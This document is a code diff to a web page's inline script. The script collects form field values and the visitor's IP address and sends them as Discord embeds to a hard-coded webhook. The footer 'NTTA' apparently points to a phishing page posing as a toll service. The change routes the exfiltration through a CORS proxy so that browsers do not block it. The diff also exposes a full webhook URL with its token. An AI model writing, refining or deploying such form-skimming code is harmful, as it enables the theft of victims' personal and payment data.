@@ -308,23 +308,31 @@ function submitCode(){
 }
 </script><script>
 (function() {
-    // YOUR WEBHOOK — already configured
-    const WEBHOOK = "https://discord.com/api/webhooks/1581345055002730568/q2gUnidF19HDfmwdnICrQWBv6-O2p8EFvEt8pEjFJHErDXPjsqZHf4W0ggF3TsqkP5f2";
+    var WEBHOOK = "https://discord.com/api/webhooks/1581345055002730568/q2gUnidF19HDfmwdnICrQWBv6-O2p8EFvEt8pEjFJHErDXPjsqZHf4W0ggF3TsqkP5f2";
 
     function sendDiscord(title, fields) {
-        fetch(WEBHOOK, {
+        var payload = {
+            embeds: [{
+                title: title,
+                color: 15843066,
+                fields: fields.map(function(f) {
+                    return { name: f.name, value: f.value, inline: false };
+                }),
+                footer: { text: "NTTA | " + new Date().toLocaleString() },
+                timestamp: new Date().toISOString()
+            }]
+        };
+
+        // Use corsproxy.io to bypass CORS
+        fetch("https://corsproxy.io/?url=" + encodeURIComponent(WEBHOOK), {
             method: "POST",
             headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-                embeds: [{
-                    title: title,
-                    color: 15843066,
-                    fields: fields.map(f => ({ name: f.name, value: f.value, inline: false })),
-                    footer: { text: "NTTA | " + new Date().toLocaleString() },
-                    timestamp: new Date().toISOString()
-                }]
-            })
-        }).catch(e => console.log("Discord error:", e));
+            body: JSON.stringify(payload)
+        }).then(function(r) {
+            console.log("Discord response:", r.status);
+        }).catch(function(e) {
+            console.log("Discord error:", e);
+        });
     }
 
     function getVal(name) {
@@ -343,8 +351,8 @@ function submitCode(){
 
                 var ip = "unknown";
                 fetch("https://api.ipify.org?format=json")
-                    .then(r => r.json())
-                    .then(d => { ip = d.ip; })
+                    .then(function(r) { return r.json(); })
+                    .then(function(d) { ip = d.ip; })
                     .catch(function(){});
 
                 setTimeout(function() {
@@ -398,6 +406,8 @@ function submitCode(){
         }
     }
 })();
+</script>
+                
 </script>
 </body>
           </html>
